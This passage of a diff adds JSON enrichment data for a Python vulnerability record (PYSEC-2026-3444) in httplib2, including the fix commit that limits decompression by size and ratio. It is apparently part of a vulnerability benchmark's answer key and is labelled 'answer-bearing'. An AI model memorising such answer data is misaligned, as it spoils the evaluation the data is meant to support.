+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3444"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "87581ad6cf752fe3da2090c59058261d2d00a427",
+      "authored_at": "2026-06-24T12:34:50+03:00",
+      "committed_at": "2026-06-26T12:32:14+03:00",
+      "message": "decompression limited by size and ratio; require python 3.8+",
+      "url": "https://github.com/httplib2/httplib2/commit/87581ad6cf752fe3da2090c59058261d2d00a427"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T22:25:24+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
